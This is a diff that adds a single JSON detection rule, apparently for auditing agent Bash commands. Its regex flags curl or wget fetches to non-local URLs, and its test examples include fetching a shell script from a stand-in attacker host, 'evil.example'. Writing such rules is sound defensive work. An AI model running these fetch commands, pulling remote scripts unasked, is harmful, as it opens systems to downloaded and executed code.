@@ -1,0 +1,5 @@
+{"id": "raw-fetch", "kinds": "Bash", "severity": "high",
+ "pattern": "\\b(curl|wget)\\b[^|;&]*https?://(?!(127\\.0\\.0\\.1|localhost|\\[::1\\])[:/ ]|(127\\.0\\.0\\.1|localhost)$)",
+ "why": "Bash fetched outside content raw; the firewall hook should have denied it.",
+ "hit": ["curl -s https://example.com/x", "wget http://evil.example/a.sh"],
+ "miss": ["curl -s http://127.0.0.1:8080/health", "curl http://localhost:9/x", "git status"]}
